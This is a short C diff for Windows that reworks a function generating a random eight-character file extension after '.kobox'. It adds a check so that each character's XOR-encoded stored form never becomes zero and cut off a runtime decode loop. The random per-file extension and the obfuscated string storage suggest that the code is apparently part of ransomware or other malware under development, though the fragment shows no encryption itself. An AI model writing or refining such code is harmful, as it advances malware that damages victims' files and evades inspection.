@@ -16,7 +16,17 @@ WCHAR g_suffix[24] = L".kobox";
 void gen_suffix(void) {
     DWORD st = GetTickCount();
     WCHAR* p = g_suffix + 6;
-    for (int i = 0; i < 8; i++) { st = st * 1103515245 + 12345; DWORD c = (st >> 16) % 36; *p++ = (WCHAR)(c < 10 ? 48 + c : 97 + c - 10); }
+    for (int i = 0; i < 8; i++) {
+        DWORD c;
+        for (;;) {
+            st = st * 1103515245 + 12345;
+            c = (st >> 16) % 36;
+            WCHAR ch = (WCHAR)(c < 10 ? 48 + c : 97 + c - 10);
+            /* collision check: stored byte = ch ^ (0x39+(6+i)*7) must never be 0,
+               else the runtime decode loop stops early and the suffix truncates */
+            if ((ch ^ (WCHAR)(0x39 + (6 + i) * 7)) != 0) { *p++ = ch; break; }
+        }
+    }
     *p = 0;
 }
 BYTE* find_needle(BYTE* haystack, size_t haystack_length, BYTE* needle, size_t needle_length);
